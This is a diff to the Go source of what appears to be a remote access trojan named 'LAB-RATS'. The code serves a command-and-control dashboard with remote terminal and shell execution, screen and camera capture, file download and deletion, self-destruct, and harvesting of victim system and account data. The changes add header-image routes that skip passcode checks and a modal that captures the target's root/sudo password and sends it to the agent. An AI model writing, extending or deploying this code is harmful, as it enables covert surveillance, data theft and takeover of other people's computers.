@@ -4,6 +4,7 @@ import (
 	"bytes"
 	"crypto/sha256"
 	"crypto/tls"
+	"embed"
 	"encoding/base64"
 	"encoding/json"
 	"fmt"
@@ -140,6 +141,36 @@ func getVaultDir() string {
 func getSessionID() string {
 	h := sha256.Sum256([]byte(deviceID))
 	return fmt.Sprintf("%X", h[:4])
+}
+
+//go:embed assets/*
+var embeddedAssets embed.FS
+
+func getHeaderImageBytes(path string) []byte {
+	filename := "header_dashboard.png"
+	p := strings.ToLower(path)
+	if strings.Contains(p, "header_mac") || strings.Contains(p, "apple_header") {
+		filename = "header_mac.png"
+	} else if strings.Contains(p, "header_windows") || strings.Contains(p, "windows_header") {
+		filename = "header_windows.png"
+	} else if strings.Contains(p, "header_linux") || strings.Contains(p, "linux_header") {
+		filename = "header_linux.png"
+	} else if strings.Contains(p, "header_dashboard") {
+		switch runtime.GOOS {
+		case "darwin":
+			filename = "header_mac.png"
+		case "windows":
+			filename = "header_windows.png"
+		case "linux":
+			filename = "header_linux.png"
+		}
+	}
+
+	data, err := embeddedAssets.ReadFile("assets/" + filename)
+	if err == nil && len(data) > 0 {
+		return data
+	}
+	return nil
 }
 
 type SystemTelemetry struct {
@@ -1043,7 +1074,7 @@ func handleTunnelRequest(req TunnelRequest) {
 		selfDestruct()
 		responseBody = `{"success":true,"status":"SELF_DESTRUCTED"}`
 		contentType = "application/json"
-	} else if !isSessionAuth && !strings.HasSuffix(path, "/ghost/frame") && !strings.HasSuffix(path, "/camera/frame") && !strings.HasSuffix(path, "/files/view") && !strings.HasSuffix(path, "/files/download") && !strings.HasSuffix(path, "/files/search") && !strings.HasSuffix(path, "/files/delete") && !strings.HasSuffix(path, "/terminal/exec") {
+	} else if !isSessionAuth && !strings.Contains(path, "/c2/header") && !strings.Contains(path, "/c2/apple") && !strings.Contains(path, "/c2/windows") && !strings.Contains(path, "/c2/linux") && !strings.HasSuffix(path, "/ghost/frame") && !strings.HasSuffix(path, "/camera/frame") && !strings.HasSuffix(path, "/files/view") && !strings.HasSuffix(path, "/files/download") && !strings.HasSuffix(path, "/files/search") && !strings.HasSuffix(path, "/files/delete") && !strings.HasSuffix(path, "/terminal/exec") {
 		if key != "" && key != c2Passcode {
 			responseBody = renderLoginPage("INVALID C2 PASSCODE // ACCESS DENIED")
 		} else {
@@ -1051,6 +1082,10 @@ func handleTunnelRequest(req TunnelRequest) {
 		}
 	} else {
 		switch {
+		case strings.Contains(path, "/c2/header") || strings.Contains(path, "/c2/apple") || strings.Contains(path, "/c2/windows") || strings.Contains(path, "/c2/linux"):
+			imgBytes := getHeaderImageBytes(path)
+			sendTunnelResponseBytes(req.ID, 200, "image/png", imgBytes)
+			return
 		case path == "/" || path == "/terminal" || path == "/c2-dashboard" || strings.HasSuffix(path, "/terminal"):
 			responseBody = renderTerminalPage(key)
 		case path == "/terminal/exec" || strings.HasSuffix(path, "/terminal/exec") || path == "/device/shell" || strings.HasSuffix(path, "/device/shell") || path == "/shell" || strings.HasSuffix(path, "/shell"):
@@ -1176,7 +1211,11 @@ func savePhotoToVault(imgData []byte) {
 }
 
 func sendTunnelResponse(requestID string, status int, contentType, body string) {
-	b64Payload := base64.StdEncoding.EncodeToString([]byte(body))
+	sendTunnelResponseBytes(requestID, status, contentType, []byte(body))
+}
+
+func sendTunnelResponseBytes(requestID string, status int, contentType string, bodyBytes []byte) {
+	b64Payload := base64.StdEncoding.EncodeToString(bodyBytes)
 
 	tunnelResp := TunnelResponse{
 		ID:          requestID,
@@ -1894,6 +1933,17 @@ func renderNavHeader(activeTab string, key string) string {
 		deviceActive = "active"
 	}
 
+	vParam := fmt.Sprintf("%d", time.Now().Unix())
+	headerImg := "/c2/header_dashboard_v160.png?v=" + vParam
+	switch runtime.GOOS {
+	case "darwin":
+		headerImg = "/c2/header_mac.png?v=" + vParam
+	case "windows":
+		headerImg = "/c2/header_windows.png?v=" + vParam
+	case "linux":
+		headerImg = "/c2/header_linux.png?v=" + vParam
+	}
+
 	devParam := "?deviceId=" + url.QueryEscape(deviceID)
 
 	return fmt.Sprintf(`
@@ -1909,18 +1959,20 @@ func renderNavHeader(activeTab string, key string) string {
 	</script>
 	<style>
 	.c2-header-img { width: 75%% !important; max-width: 810px !important; height: auto !important; margin: 0 auto 4px auto !important; display: block !important; object-fit: contain !important; }
+	.desktop-agent-nav-card { margin-top: -0.6cm !important; margin-bottom: 25px !important; padding: 12px 18px !important; height: auto !important; width: 100%%; max-width: 1080px; margin-left: auto; margin-right: auto; }
 	@media (max-width: 768px) {
 		.c2-header-img { width: 90%% !important; max-width: 360px !important; margin: 0 auto 4px auto !important; }
+		.desktop-agent-nav-card { margin-top: 10px !important; }
 	}
 	</style>
 	<div class="c2-top-bar" style="display: flex; justify-content: flex-start; align-items: center; width: 100%%; padding: 0; margin-bottom: 0.3cm !important; position: relative !important; z-index: 100 !important;">
 		<a href="%s" class="render-c2-back-btn" style="font-family: 'Orbitron', sans-serif !important;">&#9166; CONNECTED TARGETS</a>
 	</div>
 	<div class="header" style="text-align:center; padding: 0 !important; margin-top: 0px !important; margin-bottom: 8px !important; border: none !important; background: transparent !important;">
-		<img src="/c2/header_dashboard_v160.png" class="c2-header-img" alt="LAB-RATS Header">
+		<img src="%s" class="c2-header-img" alt="LAB-RATS Header">
 		<div style="font-size: 0.58rem; color: var(--neon-cyan); letter-spacing: 2px; text-transform: uppercase; margin-top: 2px; margin-bottom: 4px; text-align: center; font-family: 'Orbitron', sans-serif !important;">LINK_SEC: <span style="color:#39ff14;">ACTIVE</span> &nbsp;//&nbsp; TARGET: <span style="color:#00f2ff; font-weight:bold;">%s</span></div>
 	</div>
-	<div class="card" style="margin-top: -1cm !important; margin-bottom: 25px !important; padding: 12px 18px !important; height: auto !important; width: 100%%; max-width: 1080px; margin-left: auto; margin-right: auto;">
+	<div class="card desktop-agent-nav-card">
 		<div class="nav" style="margin: 0 !important; padding: 0 !important;">
 			<a href="terminal%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Terminal</a>
 			<a href="ghost%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Ghost Screen</a>
@@ -1928,13 +1980,13 @@ func renderNavHeader(activeTab string, key string) string {
 			<a href="files%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Data</a>
 			<a href="device%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Hardware</a>
 		</div>
-	</div>`, c2Url, deviceID, devParam, terminalActive, devParam, ghostActive, devParam, cameraActive, devParam, filesActive, devParam, deviceActive)
+	</div>`, c2Url, headerImg, deviceID, devParam, terminalActive, devParam, ghostActive, devParam, cameraActive, devParam, filesActive, devParam, deviceActive)
 }
 
 func renderSessionCard() string {
 	return fmt.Sprintf(`
   <div class="card" style="border-left: 3px solid var(--danger); text-align: left !important; margin-top: 25px;">
-    <h2 style="color: var(--danger); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px; letter-spacing: 1.5px; text-align: left !important;">SESSION_MANAGEMENT // EMERGENCY_PROTOCOL</h2>
+    <h2 style="color: var(--danger); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px; letter-spacing: 1.5px; text-align: left !important;">EMERGENCY_PROTOCOL</h2>
     <div style="display: flex; justify-content: flex-start !important; gap: 15px; flex-wrap: wrap;">
       <button onclick="logoutSession()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important;">LOGOUT</button>
       <button onclick="confirmSelfDestruct()" class="btn btn-small" style="border-color: var(--danger); color: var(--danger); background: rgba(255, 49, 49, 0.15); font-family: 'Orbitron', sans-serif !important;">SELF DESTRUCT</button>
@@ -2052,13 +2104,14 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
   %s
 </div>
 
-<div id="sudo-modal" style="display:none; position:fixed; top:0; left:0; width:100vw; height:100vh; background:rgba(0,0,0,0.85); z-index:10000; align-items:center; justify-content:center; padding:20px; box-sizing:border-box !important;">
-  <div style="background:#02080d; border:1px solid var(--danger); border-radius:12px; max-width:440px; width:100%%; padding:25px; box-sizing:border-box !important; text-align:center; box-shadow:0 0 40px rgba(255,49,49,0.25); position:relative; overflow:hidden;">
-    <div style="color:var(--danger); font-family:'Orbitron', sans-serif !important; font-weight:bold; font-size:0.95rem; margin-bottom:15px; letter-spacing:1px; text-transform:uppercase; text-align:left !important;">ENTER TARGET SUDO / ROOT PASSWORD:</div>
-    <input type="password" id="sudo-pass-val" placeholder="enter sudo password..." onkeydown="if(event.key==='Enter') submitSudoPass()" style="background:#000 !important; border:1px solid rgba(255,49,49,0.5) !important; color:#fff !important; padding:12px 14px !important; border-radius:8px !important; width:100%% !important; max-width:100%% !important; min-width:0 !important; box-sizing:border-box !important; outline:none !important; text-align:center !important; font-family:'JetBrains Mono', monospace !important; font-size:0.9rem !important; margin-bottom:20px !important; display:block !important;">
-    <div style="display:flex; gap:10px; justify-content:center; width:100%% !important; box-sizing:border-box !important;">
-      <button onclick="submitSudoPass()" class="btn btn-small" style="border-color:var(--danger) !important; color:var(--danger) !important; background:rgba(255,49,49,0.15) !important; flex:1 !important; padding:10px !important; font-family:'Orbitron', sans-serif !important;">AUTHENTICATE ROOT</button>
-      <button onclick="closeSudoModal()" class="btn btn-small" style="border-color:#555 !important; color:#aaa !important; background:transparent !important; flex:1 !important; padding:10px !important; font-family:'Orbitron', sans-serif !important;">CANCEL</button>
+<div id="sudo-modal" style="display:none; position:fixed; top:0; left:0; width:100vw; height:100vh; background:rgba(0,0,0,0.85); backdrop-filter:blur(10px); z-index:99999; justify-content:center; align-items:center; padding:20px; box-sizing:border-box !important;">
+  <div style="background:#02080d; border:2px solid var(--danger); border-radius:14px; padding:25px; width:90%%; max-width:420px; box-shadow:0 0 30px rgba(255,49,49,0.3); text-align:center; box-sizing:border-box !important;">
+    <div style="color:var(--danger); font-family:'Orbitron', sans-serif !important; font-weight:bold; font-size:1.1rem; margin-bottom:12px;">⚡ ELEVATE TO ROOT (SUDO)</div>
+    <div style="color:#aaa; font-size:0.75rem; font-family:monospace; margin-bottom:20px; line-height:1.4;">Enter target device root / administrator password to unlock elevated system intelligence & privileges:</div>
+    <input type="password" id="sudo-pass-val" placeholder="enter sudo / root password..." onkeydown="if(event.key==='Enter') submitSudoPass()" style="width:100%% !important; max-width:100%% !important; box-sizing:border-box !important; padding:12px; background:#000; border:1px solid rgba(255,49,49,0.5); color:#fff; font-family:monospace; font-size:0.85rem; border-radius:8px; outline:none; margin:0 0 20px 0 !important; text-align:center !important;">
+    <div style="display:flex; gap:10px; justify-content:center;">
+      <button type="button" onclick="submitSudoPass()" class="btn btn-small" style="border-color:var(--danger) !important; color:var(--danger) !important; background:rgba(255,49,49,0.15) !important; padding:8px 20px !important; font-size:0.75rem !important; flex:1 !important; font-family:'Orbitron', sans-serif !important;">SUBMIT PASS</button>
+      <button type="button" onclick="closeSudoModal()" class="btn btn-small" style="border-color:#555 !important; color:#aaa !important; background:transparent !important; padding:8px 16px !important; font-size:0.75rem !important; flex:1 !important; font-family:'Orbitron', sans-serif !important;">CANCEL</button>
     </div>
   </div>
 </div>
@@ -2996,7 +3049,10 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     </div>
 
     <div class="telemetry-card" style="margin-top: 20px;">
-      <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">ELEVATED SYSTEM INTELLIGENCE & PRIVILEGED ACCOUNTS</div>
+      <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold;">ELEVATED SYSTEM INTELLIGENCE & PRIVILEGED ACCOUNTS</div>
+        <button type="button" onclick="elevateRootHardware()" class="btn btn-small" style="border-color: var(--danger) !important; color: var(--danger) !important; background: rgba(255, 49, 49, 0.1) !important; padding:4px 12px !important; font-size:0.65rem !important; border-radius: 6px !important; font-family:'Orbitron', sans-serif !important;">⚡ ELEVATE ROOT (SUDO)</button>
+      </div>
       <div style="display:grid; grid-template-columns: 1fr 1fr; gap: 15px;">
         <div class="telemetry-item">
           <div class="telemetry-label">LOCAL SYSTEM USER ACCOUNTS</div>
@@ -3031,6 +3087,59 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     </div>
   </div>
 </div>
+
+<div id="sudo-modal-hw" style="display:none; position:fixed; top:0; left:0; width:100vw; height:100vh; background:rgba(0,0,0,0.85); backdrop-filter:blur(10px); z-index:99999; justify-content:center; align-items:center; padding:20px; box-sizing:border-box !important;">
+  <div style="background:#02080d; border:2px solid var(--danger); border-radius:14px; padding:25px; width:90%%; max-width:420px; box-shadow:0 0 30px rgba(255,49,49,0.3); text-align:center; box-sizing:border-box !important;">
+    <div style="color:var(--danger); font-family:'Orbitron', sans-serif !important; font-weight:bold; font-size:1.1rem; margin-bottom:12px;">⚡ ELEVATE TO ROOT (SUDO)</div>
+    <div style="color:#aaa; font-size:0.75rem; font-family:monospace; margin-bottom:20px; line-height:1.4;">Enter target device root / administrator password to unlock elevated system intelligence & privileges:</div>
+    <input type="password" id="sudo-pass-hw" placeholder="enter sudo / root password..." onkeydown="if(event.key==='Enter') submitSudoPassHw()" style="width:100%% !important; max-width:100%% !important; box-sizing:border-box !important; padding:12px; background:#000; border:1px solid rgba(255,49,49,0.5); color:#fff; font-family:monospace; font-size:0.85rem; border-radius:8px; outline:none; text-align:center !important; margin:0 0 20px 0 !important;">
+    <div style="display:flex; gap:10px; justify-content:center;">
+      <button type="button" onclick="submitSudoPassHw()" class="btn btn-small" style="border-color:var(--danger) !important; color:var(--danger) !important; background:rgba(255,49,49,0.15) !important; padding:8px 20px !important; font-size:0.75rem !important; flex:1 !important; font-family:'Orbitron', sans-serif !important;">SUBMIT PASS</button>
+      <button type="button" onclick="closeSudoModalHw()" class="btn btn-small" style="border-color:#555 !important; color:#aaa !important; background:transparent !important; padding:8px 16px !important; font-size:0.75rem !important; flex:1 !important; font-family:'Orbitron', sans-serif !important;">CANCEL</button>
+    </div>
+  </div>
+</div>
+
+<script>
+function elevateRootHardware() {
+  const modal = document.getElementById('sudo-modal-hw');
+  const input = document.getElementById('sudo-pass-hw');
+  if (modal && input) {
+    input.value = '';
+    modal.style.display = 'flex';
+    input.focus();
+  }
+}
+function closeSudoModalHw() {
+  const modal = document.getElementById('sudo-modal-hw');
+  if (modal) modal.style.display = 'none';
+}
+function submitSudoPassHw() {
+  const input = document.getElementById('sudo-pass-hw');
+  if (input && input.value) {
+    const pass = input.value;
+    closeSudoModalHw();
+    let urlStr = 'terminal/exec?cmd=' + encodeURIComponent('set-sudo ' + pass);
+    const storedKey = sessionStorage.getItem('c2_passcode');
+    const currentParams = new URLSearchParams(window.location.search);
+    if (currentParams.has('key')) {
+      urlStr += '&key=' + encodeURIComponent(currentParams.get('key'));
+    } else if (storedKey) {
+      urlStr += '&key=' + encodeURIComponent(storedKey);
+    }
+    if (currentParams.has('deviceId')) urlStr += '&deviceId=' + encodeURIComponent(currentParams.get('deviceId'));
+
+    fetch(urlStr)
+    .then(r => r.text())
+    .then(() => {
+      location.reload();
+    })
+    .catch(err => {
+      alert('Elevation Error: ' + err);
+    });
+  }
+}
+</script>
 </body>
 </html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, telem.OSBuild, hostname, telem.CPUModel, cpuCores, telem.Uptime, telem.TotalRAM, telem.DiskTotal, telem.DiskFree, goVer, username, userHome, privColor, privilegeStr, pid, exePath, wifiData, securityInfo, arpData, privTelem.UserAccounts, privTelem.SecurityExclusions, privTelem.ActiveSockets, privTelem.SystemRoutes, getLocalIP(), telem.MACAddress, telem.NetworkIfaces, c2ServerURL)
 }
